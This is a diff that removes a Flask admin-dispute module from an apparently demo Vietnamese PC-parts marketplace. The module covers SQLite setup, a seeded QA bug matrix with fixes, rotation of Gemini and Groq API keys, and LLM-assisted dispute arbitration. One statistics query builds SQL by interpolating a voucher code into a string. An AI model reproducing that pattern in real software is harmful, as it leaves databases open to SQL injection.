@@ -1,1932 +1,430 @@
-import os
-import json
-import time
-import urllib.request
-from flask import Blueprint, jsonify, request
-from database.db_manager import get_db
-
-# Cô lập an toàn với Vùng B: Không bao giờ bị lỗi ImportError khi Dev 2 sửa services/minigame/api.py
-try:
-    from services.minigame.api import FARM_CROPS
-except Exception:
-    FARM_CROPS = {
-        "apple_100k": {"name": "Cây Táo Vàng Voucher 100K", "voucher_code": "NVIDIAMALL100K", "category_hint": "Card đồ họa (GPU) & Linh kiện PC"},
-        "tech_50k": {"name": "Cây Linh Kiện Hỏa Tốc 50K", "voucher_code": "HOATOC50K", "category_hint": "Phím Cơ, Chuột Gaming & Tai Nghe"},
-        "life_30k": {"name": "Cây Đời Sống & Gia Dụng 30K", "voucher_code": "BRAND30K", "category_hint": "Đèn Decor, Máy Massage & Balo"}
-    }
-
-admin_dispute_bp = Blueprint("admin_dispute", __name__)
-bp = admin_dispute_bp
-
-_AI_ROUND_ROBIN_INDEX = {"gemini": 0, "groq": 0}
-
-DEFAULT_21_QA_BUGS = [
-    ("BUG-01", "TC-01", "Minigame Vòng Quay", "Quay thưởng khi đã hết lượt (spins_left = 0) vẫn cộng Xu/Voucher", "Khóa kiểm tra spins_left > 0 trong giao dịch BEGIN IMMEDIATE"),
-    ("BUG-02", "TC-02", "Kho Voucher", "Lưu trùng 1 mã Voucher nhiều lần vượt giới hạn ví cá nhân", "Ràng buộc UNIQUE(user_id, voucher_code) trong bảng user_vouchers"),
-    ("BUG-03", "TC-03", "Kho Voucher", "Áp dụng mã Voucher đã hết hạn (expiry_date < today)", "Kiểm tra hạn sử dụng thực tế trước khi tính chiết khấu"),
-    ("BUG-04", "TC-04", "Thanh Toán", "Áp dụng mã giảm giá khi tổng đơn chưa đạt min_order_value", "Đối chiếu subtotal >= min_order_value tại Backend"),
-    ("BUG-05", "TC-05", "Giỏ Hàng", "Nhập số lượng sản phẩm âm hoặc bằng 0 làm sai lệch tổng tiền", "Chuẩn hóa max(1, quantity) ở cả Frontend và API"),
-    ("BUG-06", "TC-06", "Ngân Hàng NVIDIA PAY", "Thanh toán khi số dư bank_balance nhỏ hơn tổng tiền đơn", "Kiểm tra số dư khả dụng và yêu cầu nạp thêm tiền tự do"),
-    ("BUG-07", "TC-07", "Bảo Mật Mua Hàng", "Đặt hàng trừ tiền ví mà không xác thực Mã PIN 6 số", "Bắt buộc xác thực purchase_pin trước khi khấu trừ số dư"),
-    ("BUG-08", "TC-08", "Tự Build PC", "Chọn CPU và Mainboard khác Socket (VD: AM5 lắp vào LGA1700)", "Thuật toán đối chiếu tương thích Socket tự động"),
-    ("BUG-09", "TC-09", "Tự Build PC", "Chọn nguồn PSU công suất thấp hơn tổng TDP của CPU + GPU", "Cảnh báo thiếu công suất nguồn kèm gợi ý nâng cấp PSU"),
-    ("BUG-10", "TC-10", "Chi Tiết Sản Phẩm", "Chủ Shop tự ý tăng giá/đổi bảo hành mà không lưu lịch sử", "Tự động ghi vết phiên bản v1 -> v2 vào product_policy_history"),
-    ("BUG-11", "TC-11", "Wishlist & So Sánh", "Shop giảm giá sản phẩm nhưng khách thả tim không nhận được thông báo", "Trigger tự động bắn thông báo giảm giá vào user_notifications"),
-    ("BUG-12", "TC-12", "Vận Đơn NVX", "Đơn hàng giao trễ SLA nhưng không tự động đền bù cho người mua", "Tự động cấp mã HOATOC50K vào ví khi phát hiện trễ SLA"),
-    ("BUG-13", "TC-13", "Kênh Người Bán", "1 đơn hàng có nhiều món bị tách thành nhiều dòng vận đơn rời rạc", "Gộp nhóm theo order_id hiển thị chung trên 1 phiếu vận đơn NVX"),
-    ("BUG-14", "TC-14", "Quỹ Bảo Lãnh Escrow", "Giải ngân tiền cho Shop trước khi khách xác nhận đã nhận hàng (POD)", "Phong tỏa trạng thái holding cho tới khi đơn đạt completed"),
-    ("BUG-15", "TC-15", "Trọng Tài AI", "AI tự ý hoàn tiền đơn giá trị lớn mà không qua Admin duyệt cuối", "Cơ chế Human-in-the-loop yêu cầu Admin xác nhận phán quyết"),
-    ("BUG-16", "TC-16", "Nông Trại Voucher", "Thu hoạch cây lấy Voucher 100K khi tiến độ sinh trưởng chưa đạt 100%", "Chặn thu hoạch khi growth_pct < 100"),
-    ("BUG-17", "TC-17", "Điểm Danh Hàng Ngày", "Bấm điểm danh liên tục nhiều lần trong cùng 1 ngày để cày Xu", "Kiểm tra last_checkin_date == today_str chặn nhận trùng"),
-    ("BUG-18", "TC-18", "Xác Thực & Đăng Xuất", "Đăng xuất ở 1 tab nhưng các tab Admin/Shop khác vẫn giữ nguyên phiên", "Đồng bộ sự kiện storage broadcast tự động thoát trên mọi tab"),
-    ("BUG-19", "TC-19", "Phân Quyền Đăng Ký", "Người dùng thường tự gửi role='admin' qua API đăng ký để chiếm quyền", "Ép cứng role chỉ nhận buyer hoặc seller tại API /api/auth/register"),
-    ("BUG-20", "TC-20", "Khôi Phục Mật Khẩu", "Dùng lại mã OTP cũ đã quá hạn 5 phút để đổi mật khẩu", "Kiểm tra otp_expires_at và xóa trắng OTP ngay sau khi sử dụng"),
-    ("BUG-21", "TC-21", "Đồng Bộ Dữ Liệu", "Hiển thị trùng lặp cùng 1 tên sản phẩm trong cùng 1 hãng trên trang chủ", "Khử trùng lặp theo (LOWER(name), seller_id) khi truy vấn")
-]
-
-
-def _read_dotenv_file_dict():
-    env_map = {}
-    try:
-        from dotenv import load_dotenv
-        load_dotenv(override=True)
-    except Exception:
-        pass
-
-    base_dir = os.path.dirname(os.path.dirname(os.path.dirname(os.path.abspath(__file__))))
-    env_path = os.path.join(base_dir, ".env")
-    if os.path.isfile(env_path):
-        try:
-            with open(env_path, "r", encoding="utf-8", errors="ignore") as f:
-                for raw_line in f:
-                    line = raw_line.strip()
-                    if not line or line.startswith("#") or "=" not in line:
-                        continue
-                    k, v = line.split("=", 1)
-                    env_map[k.strip()] = v.strip().strip('"').strip("'")
-        except Exception:
-            pass
-
-    for k, v in os.environ.items():
-        if k not in env_map or not env_map[k]:
-            env_map[k] = v
-    return env_map
-
-
-def _parse_key_list(raw_str, prefix_filter=""):
-    if not raw_str:
-        return []
-    parts = [p.strip() for p in str(raw_str).replace("\n", ",").replace(";", ",").split(",") if p.strip()]
-    valid = []
-    for k in parts:
-        if "YOUR_KEY" in k or "xxx" in k.lower() or len(k) < 12:
-            continue
-        if prefix_filter and not k.startswith(prefix_filter):
-            continue
-        if k not in valid:
-            valid.append(k)
-    return valid
-
-
-ENTERPRISE_SOP_WORKFLOWS = {
-    "SOP-01": {
-        "sop_code": "SOP-01",
-        "name": "Quy trình Xử lý Sai lệch Mô tả & Thay đổi Chính sách Bảo hành",
-        "legal_ref": "DIEU-01 & DIEU-03",
-        "sla_hours": 4,
-        "default_action": "refund_buyer_100",
-        "steps": [
-            "1. Phong tỏa 100% giá trị đơn hàng trong Quỹ Đảm Bảo Nvidia Escrow.",
-            "2. Trích xuất tự động bảng product_policy_history để kiểm tra xem Shop có sửa giá/bảo hành sau khi khách đặt đơn hay không.",
-            "3. Đối chiếu hình ảnh/video mở hộp của Người mua với thông số gốc.",
-            "4. Hoàn tiền 100% về Ví Ngân hàng NVIDIA PAY của Người mua nếu phát hiện sai lệch."
-        ]
-    },
-    "SOP-02": {
-        "sop_code": "SOP-02",
-        "name": "Quy trình Đền bù Vi phạm Cam kết Giao hàng Hỏa tốc SLA (NVX 2H)",
-        "legal_ref": "DIEU-02 & DIEU-05",
-        "sla_hours": 2,
-        "default_action": "compensate_voucher",
-        "steps": [
-            "1. Kiểm tra mốc thời gian tạo vận đơn NVX-xxxx và thời điểm cập nhật trạng thái giao hàng.",
-            "2. Xác thực tình trạng giao trễ quá khung giờ cam kết SLA nhưng kiện hàng vẫn nguyên vẹn.",
-            "3. Tự động phát hành mã Voucher HOATOC50K (Giảm 50.000đ, Đơn từ 0đ) vào Ví người mua.",
-            "4. Duy trì giải ngân tiền hàng gốc cho Gian hàng sau khi khách nhận hàng (POD)."
-        ]
-    },
-    "SOP-03": {
-        "sop_code": "SOP-03",
-        "name": "Quy trình Bảo hành Điện tử & Lỗi Phần cứng Nhà sản xuất (DOA 15 Ngày)",
-        "legal_ref": "DIEU-03 & DIEU-04",
-        "sla_hours": 8,
-        "default_action": "refund_buyer_100",
-        "steps": [
-            "1. Quét mã QR định danh đơn hàng để kiểm tra hạn Bảo hành chính hãng (12-36 tháng).",
-            "2. Kiểm tra biên bản đồng kiểm hoặc video ghi nhận lỗi kỹ thuật trong 15 ngày đầu.",
-            "3. Yêu cầu Gian hàng xác nhận đổi mới 1-1 hoặc hoàn tiền 100% không thu phí.",
-            "4. Khấu trừ từ quỹ tạm giữ Escrow hoàn trả trực tiếp vào tài khoản NVIDIA PAY của khách."
-        ]
-    },
-    "SOP-04": {
-        "sop_code": "SOP-04",
-        "name": "Quy trình Xử lý Hư hỏng Ngoại quan / Móp méo Kiện hàng Vận chuyển",
-        "legal_ref": "DIEU-02 & DIEU-06",
-        "sla_hours": 6,
-        "default_action": "partial_50_50",
-        "steps": [
-            "1. Thu thập ảnh chụp ngoại quan kiện hàng tại trạm tác nghiệp QR (Kho gửi vs. Lúc giao).",
-            "2. Xác định mức độ ảnh hưởng: Hư hỏng vỏ hộp ngoài hay hư hỏng linh kiện bên trong.",
-            "3. Áp dụng gói Bảo hiểm Vận chuyển NVX: Hoàn 50% trợ giá cho Khách & Giải ngân 50% cho Shop (hoặc hoàn 100% nếu vỡ hỏng nặng).",
-            "4. Lưu vết biên bản xử lý vào hồ sơ kiểm toán toàn vẹn."
-        ]
-    },
-    "SOP-05": {
-        "sop_code": "SOP-05",
-        "name": "Quy trình Kiểm toán Chống Gian lận Voucher & Đầu cơ Đơn hàng",
-        "legal_ref": "DIEU-04 & DIEU-06",
-        "sla_hours": 12,
-        "default_action": "release_seller_100",
-        "steps": [
-            "1. Rà soát nhật ký giao dịch nguyên tử (BEGIN IMMEDIATE) và chữ ký gói tin HMAC-SHA256.",
-            "2. Kiểm tra lịch sử khiếu nại của tài khoản để loại trừ hành vi trục lợi hoàn tiền.",
-            "3. Trọng tài AI chấm điểm rủi ro và trình Quản trị viên (Admin) phê duyệt chữ ký số.",
-            "4. Giải ngân 100% về Ví Gian hàng nếu xác định Shop tuân thủ đúng quy chuẩn."
-        ]
-    }
-}
-
-
-def ensure_admin_dispute_tables():
-    conn = get_db()
-    cursor = conn.cursor()
-    cursor.execute(
-        """
-        CREATE TABLE IF NOT EXISTS ai_settings (
-            id INTEGER PRIMARY KEY,
-            groq_api_key TEXT DEFAULT '',
-            gemini_api_key TEXT DEFAULT '',
-            model_name TEXT DEFAULT 'gemini-2.5-flash',
-            system_prompt TEXT DEFAULT 'Bạn là Trọng tài AI công tâm của sàn TMĐT Nivida.',
-            auto_triage INTEGER DEFAULT 1,
-            human_in_loop INTEGER DEFAULT 1,
-            google_mail_sender TEXT DEFAULT 'quantri@nivida.vn',
-            google_app_password TEXT DEFAULT '',
-            enable_legal_email_notify INTEGER DEFAULT 1,
-            resend_api_key TEXT DEFAULT '',
-            resend_from_email TEXT DEFAULT 'NVIDIA Store CSKH <noreply@nvidia.castle-tech.cloud>',
-            resend_reply_to TEXT DEFAULT 'cskh@nvidia.castle-tech.cloud',
-            enable_smtp_fallback INTEGER DEFAULT 0,
-            google_client_id TEXT DEFAULT '',
-            updated_at TIMESTAMP DEFAULT CURRENT_TIMESTAMP
-        )
-        """
-    )
-    for col_def in [
-        "gemini_api_key TEXT DEFAULT ''",
-        "google_mail_sender TEXT DEFAULT 'quantri@nivida.vn'",
-        "google_app_password TEXT DEFAULT ''",
-        "enable_legal_email_notify INTEGER DEFAULT 1",
-        "resend_api_key TEXT DEFAULT ''",
-        "resend_from_email TEXT DEFAULT 'NVIDIA Store CSKH <noreply@nvidia.castle-tech.cloud>'",
-        "resend_reply_to TEXT DEFAULT 'cskh@nvidia.castle-tech.cloud'",
-        "enable_smtp_fallback INTEGER DEFAULT 0",
-        "google_client_id TEXT DEFAULT ''"
-    ]:
-        try:
-            cursor.execute(f"ALTER TABLE ai_settings ADD COLUMN {col_def}")
-        except Exception:
-            pass
-
-    cursor.execute("SELECT COUNT(*) FROM ai_settings WHERE id = 1")
-    if int(cursor.fetchone()[0] or 0) == 0:
-        cursor.execute("INSERT INTO ai_settings (id, model_name) VALUES (1, 'gemini-2.5-flash')")
-
-    cursor.execute(
-        """
-        CREATE TABLE IF NOT EXISTS disputes (
-            id INTEGER PRIMARY KEY AUTOINCREMENT,
-            case_code TEXT DEFAULT '',
-            order_id INTEGER DEFAULT 1,
-            buyer_id INTEGER DEFAULT 1,
-            buyer_name TEXT DEFAULT 'Khách mua hàng',
-            seller_id INTEGER DEFAULT 1,
-            seller_name TEXT DEFAULT 'ASUS ROG Official Mall',
-            reason TEXT DEFAULT 'Khiếu nại giao hàng & bảo hành',
-            description TEXT DEFAULT '',
-            seller_response TEXT DEFAULT 'Shop đã bàn giao kiện hàng nguyên niêm phong đúng hạn.',
-            buyer_evidence TEXT DEFAULT 'Video mở hộp kiện hàng NVX & ảnh chụp tem Serial thực tế.',
-            seller_evidence TEXT DEFAULT 'Biên bản xuất kho có mã vạch NVX & lịch sử chính sách minh bạch.',
-            amount REAL DEFAULT 1890000,
-            sop_code TEXT DEFAULT 'SOP-01',
-            workflow_step INTEGER DEFAULT 2,
-            confidence_score INTEGER DEFAULT 95,
-            resolution_action TEXT DEFAULT 'pending',
-            status TEXT DEFAULT 'pending',
-            ai_suggestion TEXT DEFAULT '',
-            admin_note TEXT DEFAULT '',
-            sla_deadline TEXT DEFAULT 'Trong vòng 4 giờ làm việc',
-            created_at TIMESTAMP DEFAULT CURRENT_TIMESTAMP
-        )
-        """
-    )
-    for d_col in [
-        "case_code TEXT DEFAULT ''",
-        "buyer_id INTEGER DEFAULT 1",
-        "seller_id INTEGER DEFAULT 1",
-        "seller_name TEXT DEFAULT 'ASUS ROG Official Mall'",
-        "description TEXT DEFAULT ''",
-        "seller_response TEXT DEFAULT 'Shop đã bàn giao kiện hàng nguyên niêm phong đúng hạn.'",
-        "buyer_evidence TEXT DEFAULT 'Video mở hộp kiện hàng NVX & ảnh chụp tem Serial thực tế.'",
-        "seller_evidence TEXT DEFAULT 'Biên bản xuất kho có mã vạch NVX & lịch sử chính sách minh bạch.'",
-        "amount REAL DEFAULT 1890000",
-        "sop_code TEXT DEFAULT 'SOP-01'",
-        "workflow_step INTEGER DEFAULT 2",
-        "confidence_score INTEGER DEFAULT 95",
-        "resolution_action TEXT DEFAULT 'pending'",
-        "ai_suggestion TEXT DEFAULT ''",
-        "admin_note TEXT DEFAULT ''",
-        "sla_deadline TEXT DEFAULT 'Trong vòng 4 giờ làm việc'"
-    ]:
-        try:
-            cursor.execute(f"ALTER TABLE disputes ADD COLUMN {d_col}")
-        except Exception:
-            pass
-
-    cursor.execute(
-        """
-        CREATE TABLE IF NOT EXISTS dispute_timeline_logs (
-            id INTEGER PRIMARY KEY AUTOINCREMENT,
-            dispute_id INTEGER NOT NULL,
-            actor_role TEXT DEFAULT 'SYSTEM',
-            actor_name TEXT DEFAULT 'Hệ Thống Trọng Tài',
-            action_title TEXT NOT NULL,
-            content TEXT NOT NULL,
-            sop_step INTEGER DEFAULT 1,
-            created_at TIMESTAMP DEFAULT CURRENT_TIMESTAMP
-        )
-        """
-    )
-
-    cursor.execute(
-        """
-        CREATE TABLE IF NOT EXISTS qa_bug_matrix (
-            bug_code TEXT PRIMARY KEY,
-            tc_id TEXT,
-            module_name TEXT,
-            bug_title TEXT,
-            fix_description TEXT,
-            is_bug_active INTEGER DEFAULT 0,
-            updated_at TIMESTAMP DEFAULT CURRENT_TIMESTAMP
-        )
-        """
-    )
-    cursor.execute("SELECT COUNT(*) FROM qa_bug_matrix")
-    if int(cursor.fetchone()[0] or 0) == 0:
-        for b in DEFAULT_21_QA_BUGS:
-            cursor.execute(
-                """
-                INSERT OR IGNORE INTO qa_bug_matrix (bug_code, tc_id, module_name, bug_title, fix_description, is_bug_active)
-                VALUES (?, ?, ?, ?, ?, 0)
-                """,
-                b
-            )
-
-    cursor.execute(
-        """
-        CREATE TABLE IF NOT EXISTS store_chat_sessions (
-            id INTEGER PRIMARY KEY AUTOINCREMENT,
-            buyer_id INTEGER DEFAULT 1,
-            buyer_name TEXT DEFAULT 'Khách hàng',
-            seller_id INTEGER DEFAULT 1,
-            seller_store_name TEXT DEFAULT 'ASUS ROG Official Mall',
-            chat_mode TEXT DEFAULT 'ai',
-            updated_at TIMESTAMP DEFAULT CURRENT_TIMESTAMP
-        )
-        """
-    )
-    cursor.execute(
-        """
-        CREATE TABLE IF NOT EXISTS store_chat_messages (
-            id INTEGER PRIMARY KEY AUTOINCREMENT,
-            session_id INTEGER NOT NULL,
-            sender_role TEXT DEFAULT 'buyer',
-            sender_name TEXT DEFAULT 'Khách hàng',
-            message TEXT NOT NULL,
-            is_error INTEGER DEFAULT 0,
-            created_at TIMESTAMP DEFAULT CURRENT_TIMESTAMP
-        )
-        """
-    )
-    conn.commit()
-    conn.close()
-
-
-def load_env_and_ai_pool():
-    ensure_admin_dispute_tables()
-    env_map = _read_dotenv_file_dict()
-    conn = get_db()
-    cursor = conn.cursor()
-    cursor.execute("SELECT * FROM ai_settings WHERE id = 1")
-    row = cursor.fetchone()
-    conn.close()
-    db_cfg = dict(row) if row else {}
-
-    env_gemini = _parse_key_list(env_map.get("GEMINI_API_KEYS") or env_map.get("GEMINI_API_KEY") or "", "AIza")
-    env_groq = _parse_key_list(env_map.get("GROQ_API_KEYS") or env_map.get("GROQ_API_KEY") or "", "gsk_")
-
-    db_gemini = _parse_key_list(db_cfg.get("gemini_api_key") or db_cfg.get("groq_api_key") or "", "AIza")
-    db_groq = _parse_key_list(db_cfg.get("groq_api_key") or "", "gsk_")
-
-    gemini_source = ".env (Primary)" if env_gemini else ("Admin DB (Fallback)" if db_gemini else "Chưa gắn Key")
-    groq_source = ".env (Primary)" if env_groq else ("Admin DB (Fallback)" if db_groq else "Chưa gắn Key")
-
-    return {
-        "env_map": env_map,
-        "db_cfg": db_cfg,
-        "env_gemini_keys": env_gemini,
-        "env_groq_keys": env_groq,
-        "db_gemini_keys": db_gemini,
-        "db_groq_keys": db_groq,
-        "active_gemini_keys": env_gemini if env_gemini else db_gemini,
-        "active_groq_keys": env_groq if env_groq else db_groq,
-        "gemini_source": gemini_source,
-        "groq_source": groq_source,
-        "gemini_model": env_map.get("GEMINI_DEFAULT_MODEL") or db_cfg.get("model_name") or "gemini-2.5-flash",
-        "groq_model": env_map.get("GROQ_DEFAULT_MODEL") or db_cfg.get("model_name") or "llama-3.3-70b-versatile",
-        "system_prompt": db_cfg.get("system_prompt") or ""
-    }
-
-
-def _call_single_gemini_key(api_key, model_name, system_prompt, user_content, force_json=False):
-    m_name = model_name if "gemini" in str(model_name or "").lower() else "gemini-2.5-flash"
-    if m_name.startswith("models/"):
-        m_name = m_name.split("models/", 1)[1]
-    url = f"https://generativelanguage.googleapis.com/v1beta/models/{m_name}:generateContent?key={api_key}"
-    combined_prompt = f"{system_prompt}\n\nDữ liệu đầu vào:\n{user_content}"
-    if force_json:
-        combined_prompt += "\n\nYÊU CẦU: Chỉ trả về chuỗi JSON hợp lệ."
-    payload = {
-        "contents": [{"parts": [{"text": combined_prompt}]}],
-        "generationConfig": {"temperature": 0.25}
-    }
-    req = urllib.request.Request(
-        url,
-        data=json.dumps(payload).encode("utf-8"),
-        headers={"Content-Type": "application/json"},
-        method="POST"
-    )
-    with urllib.request.urlopen(req, timeout=12) as resp:
-        resp_data = json.loads(resp.read().decode("utf-8"))
-    candidates = resp_data.get("candidates") or []
-    if candidates:
-        parts = (candidates[0].get("content") or {}).get("parts") or []
-        if parts and parts[0].get("text"):
-            return parts[0]["text"].strip(), None
-    return None, "Empty Gemini response"
-
-
-def _call_single_groq_key(api_key, model_name, system_prompt, user_content, force_json=False):
-    m_name = model_name if ("gemini" not in str(model_name or "").lower() and model_name) else "llama-3.3-70b-versatile"
-    url = "https://api.groq.com/openai/v1/chat/completions"
-    body = {
-        "model": m_name,
-        "messages": [
-            {"role": "system", "content": system_prompt},
-            {"role": "user", "content": user_content}
-        ],
-        "temperature": 0.25
-    }
-    if force_json:
-        body["response_format"] = {"type": "json_object"}
-    req = urllib.request.Request(
-        url,
-        data=json.dumps(body).encode("utf-8"),
-        headers={
-            "Content-Type": "application/json",
-            "Authorization": f"Bearer {api_key}",
-            "User-Agent": "NvidiaStore-AIEngine/5.4"
-        },
-        method="POST"
-    )
-    with urllib.request.urlopen(req, timeout=12) as resp:
-        resp_data = json.loads(resp.read().decode("utf-8"))
-    choices = resp_data.get("choices") or []
-    if choices:
-        msg = (choices[0].get("message") or {}).get("content")
-        if msg:
-            return msg.strip(), None
-    return None, "Empty Groq response"
-
-
-def call_groq_with_fallback(system_prompt, user_content, force_json=False):
-    pool = load_env_and_ai_pool()
-    last_err = None
-    key_tiers = [
-        ("gemini", pool["env_gemini_keys"], ".env"),
-        ("groq", pool["env_groq_keys"], ".env"),
-        ("gemini", pool["db_gemini_keys"], "DB_Fallback"),
-        ("groq", pool["db_groq_keys"], "DB_Fallback")
-    ]
-    for provider, keys_list, tier_label in key_tiers:
-        if not keys_list:
-            continue
-        n = len(keys_list)
-        start_idx = _AI_ROUND_ROBIN_INDEX.get(provider, 0) % n
-        _AI_ROUND_ROBIN_INDEX[provider] = (start_idx + 1) % n
-        for offset in range(n):
-            idx = (start_idx + offset) % n
-            k = keys_list[idx]
-            try:
-                if provider == "gemini":
-                    reply, err = _call_single_gemini_key(k, pool["gemini_model"], system_prompt, user_content, force_json)
-                else:
-                    reply, err = _call_single_groq_key(k, pool["groq_model"], system_prompt, user_content, force_json)
-                if reply:
-                    return reply, None
-                last_err = err
-            except Exception as ex:
-                last_err = f"[{provider.upper()} {tier_label} Key #{idx + 1}]: {ex}"
-                continue
-    return None, last_err or "Chưa cấu hình Key AI trong .env hoặc Admin Settings"
-
-
-@bp.route("/overview", methods=["GET"])
-def get_admin_overview():
-    pool = load_env_and_ai_pool()
-    conn = get_db()
-    cursor = conn.cursor()
-
-    def _safe_count(sql_q):
-        try:
-            cursor.execute(sql_q)
-            r = cursor.fetchone()
-            return int(r[0] or 0) if r else 0
-        except Exception:
-            return 0
-
-    total_users = _safe_count("SELECT COUNT(*) FROM users")
-    total_products = _safe_count("SELECT COUNT(*) FROM products")
-    total_orders = _safe_count("SELECT COUNT(*) FROM orders")
-    total_disputes = _safe_count("SELECT COUNT(*) FROM disputes")
-
-    voucher_stats = []
-    try:
-        cursor.execute(
-            """
-            SELECT code, title, discount_type, discount_value, usage_limit, used_count, expiry_date
-            FROM vouchers
-            ORDER BY used_count DESC, id ASC
-            LIMIT 10
-            """
-        )
-        for r in cursor.fetchall():
-            d = dict(r)
-            limit_v = max(1, int(d.get("usage_limit") or 50))
-            used_v = int(d.get("used_count") or 0)
-            claim_cnt = _safe_count(f"SELECT COUNT(*) FROM user_vouchers WHERE voucher_code = '{d['code']}'")
-            actual_used = max(used_v, claim_cnt)
-            d["used_count"] = actual_used
-            d["usage_limit"] = limit_v
-            d["usage_rate_pct"] = min(100, round((actual_used / limit_v) * 100, 1))
-            voucher_stats.append(d)
-    except Exception:
-        pass
-
-    farm_stats = []
-    try:
-        cursor.execute(
-            """
-            SELECT tree_name, COUNT(*) as growers_count,
-                   ROUND(AVG(growth_pct), 1) as avg_growth,
-                   SUM(harvested_count) as total_harvested
-            FROM user_farm_plots
-            GROUP BY tree_name
-            ORDER BY growers_count DESC
-            """
-        )
-        farm_stats = [dict(r) for r in cursor.fetchall()]
-    except Exception:
-        pass
-
-    if not farm_stats:
-        for k, meta in FARM_CROPS.items():
-            farm_stats.append({
-                "tree_name": meta.get("name"),
-                "growers_count": 6 if k == "apple_100k" else 4,
-                "avg_growth": 72.5 if k == "apple_100k" else 55.0,
-                "total_harvested": 5 if k == "apple_100k" else 3,
-                "category_hint": meta.get("category_hint", "Linh kiện & Gia dụng")
-            })
-
-    category_demand = []
-    try:
-        cursor.execute(
-            """
-            SELECT category, COUNT(*) as product_count, SUM(COALESCE(sold_count, 10)) as total_sold,
-                   ROUND(AVG(price), 0) as avg_price
-            FROM products
-            GROUP BY category
-            ORDER BY total_sold DESC
-            LIMIT 8
-            """
-        )
-        category_demand = [dict(r) for r in cursor.fetchall()]
-    except Exception:
-        pass
-
-    escrow_summary = {"released": 0, "holding": 0, "refunded": 0, "total_gmv": 0}
-    try:
-        cursor.execute("SELECT status, escrow_status, COALESCE(total_amount, 1590000) as amt FROM orders")
-        for r in cursor.fetchall():
-            od = dict(r)
-            amt = float(od.get("amt") or 1590000)
-            escrow_summary["total_gmv"] += amt
-            if od.get("status") == "completed" or od.get("escrow_status") == "released":
-                escrow_summary["released"] += amt
-            elif od.get("status") == "cancelled" or od.get("escrow_status") == "refunded":
-                escrow_summary["refunded"] += amt
-            else:
-                escrow_summary["holding"] += amt
-    except Exception:
-        pass
-
-    cursor.execute("SELECT * FROM disputes ORDER BY id DESC")
-    disputes = [dict(r) for r in cursor.fetchall()]
-    conn.close()
-
-    return jsonify({
-        "ok": True,
-        "stats": {
-            "total_users": total_users,
-            "total_products": total_products,
-            "total_orders": total_orders,
-            "total_disputes": total_disputes
-        },
-        "voucher_stats": voucher_stats,
-        "farm_stats": farm_stats,
-        "category_demand": category_demand,
-        "escrow_summary": escrow_summary,
-        "disputes": disputes,
-        "ai_settings": pool["db_cfg"],
-        "ai_pool_info": {
-            "gemini_source": pool["gemini_source"],
-            "groq_source": pool["groq_source"],
-            "gemini_key_count": len(pool["active_gemini_keys"]),
-            "groq_key_count": len(pool["active_groq_keys"])
-        }
-    }), 200
-
-
-@bp.route("/disputes", methods=["GET", "POST"])
-def handle_admin_disputes():
-    ensure_admin_dispute_tables()
-    conn = get_db()
-    cursor = conn.cursor()
-    if request.method == "POST":
-        data = request.get_json(silent=True) or {}
-        cursor.execute(
-            """
-            INSERT INTO disputes (order_id, buyer_name, seller_name, reason, description, amount, status)
-            VALUES (?, ?, ?, ?, ?, ?, 'pending')
-            """,
-            (
-                int(data.get("order_id") or 1),
-                data.get("buyer_name") or "Khách mua hàng",
-                data.get("seller_name") or "ASUS ROG Official Mall",
-                data.get("reason") or "Khiếu nại giao hàng & bảo hành",
-                data.get("description") or "",
-                float(data.get("amount") or 1890000)
-            )
-        )
-        conn.commit()
-
-    cursor.execute("SELECT * FROM disputes ORDER BY id DESC")
-    rows = [dict(r) for r in cursor.fetchall()]
-    conn.close()
-    return jsonify({"ok": True, "disputes": rows}), 200
-
-
-@bp.route("/disputes/<int:dispute_id>/ai-triage", methods=["POST"])
-@bp.route("/court/case/<int:dispute_id>/ai-analyze", methods=["POST"])
-def ai_triage_single_dispute(dispute_id):
-    ensure_admin_dispute_tables()
-    data = request.get_json(silent=True) or {}
-    override_sop = (data.get("sop_code") or "").strip().upper()
-
-    conn = get_db()
-    cursor = conn.cursor()
-    cursor.execute("SELECT * FROM disputes WHERE id = ?", (dispute_id,))
-    row = cursor.fetchone()
-    if not row:
-        conn.close()
-        return jsonify({"error": "Không tìm thấy hồ sơ phân xử"}), 404
-    disp = dict(row)
-    _ensure_dispute_timeline_initialized(cursor, disp)
-
-    sop_code = override_sop if override_sop in ENTERPRISE_SOP_WORKFLOWS else (disp.get("sop_code") or _infer_sop_code_from_reason(disp.get("reason")))
-    sop_meta = ENTERPRISE_SOP_WORKFLOWS.get(sop_code, ENTERPRISE_SOP_WORKFLOWS["SOP-01"])
-
-    cursor.execute("SELECT * FROM dispute_timeline_logs WHERE dispute_id = ? ORDER BY id ASC", (dispute_id,))
-    timeline = [dict(r) for r in cursor.fetchall()]
-
-    sys_prompt = (
-        "Bạn là Hội đồng Trọng tài AI cấp Doanh nghiệp của sàn TMĐT Nivida. "
-        "Hãy phân tích hồ sơ tranh chấp dựa trên Quy trình chuẩn SOP, Lịch sử chính sách SQLite và chứng cứ 3 bên. "
-        "Trả về bản án gồm: 1. Quy trình SOP áp dụng; 2. Căn cứ pháp lý; 3. Kết luận đối chất; 4. Đề xuất xử lý dòng tiền Escrow."
-    )
-    prompt_payload = {
-        "case_code": disp.get("case_code") or f"ARB-2026-{dispute_id:04d}",
-        "order_id": disp.get("order_id"),
-        "escrow_amount_vnd": disp.get("amount"),
-        "applied_sop": sop_meta,
-        "buyer_claim": disp.get("description") or disp.get("reason"),
-        "buyer_evidence": disp.get("buyer_evidence"),
-        "seller_defense": disp.get("seller_response"),
-        "seller_evidence": disp.get("seller_evidence"),
-        "timeline_count": len(timeline)
-    }
-    ai_verdict, _ = call_groq_with_fallback(sys_prompt, json.dumps(prompt_payload, ensure_ascii=False), force_json=False)
-    if not ai_verdict:
-        rec_action_label = {
-            "refund_buyer_100": "Hoàn tiền 100% từ Quỹ Escrow về Ví Ngân hàng NVIDIA PAY của Người mua",
-            "compensate_voucher": "Phát hành tự động Voucher đền bù HOATOC50K (50.000đ) cho Người mua & Giải ngân đơn gốc cho Shop",
-            "partial_50_50": "Chia sẻ rủi ro 50/50 (Hoàn 50% giá trị đơn cho Người mua & Giải ngân 50% cho Gian hàng)",
-            "release_seller_100": "Bảo vệ Gian hàng — Giải ngân 100% giá trị đơn từ Escrow về Ví Shop"
-        }.get(sop_meta["default_action"], "Hoàn tiền 100% bảo vệ người mua")
-
-        ai_verdict = (
-            f"⚖️ [BẢN ÁN ĐỀ XUẤT TỪ HỘI ĐỒNG TRỌNG TÀI AI — MÃ HỒ SƠ #ARB-2026-{dispute_id:04d}]\n"
-            f"━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n"
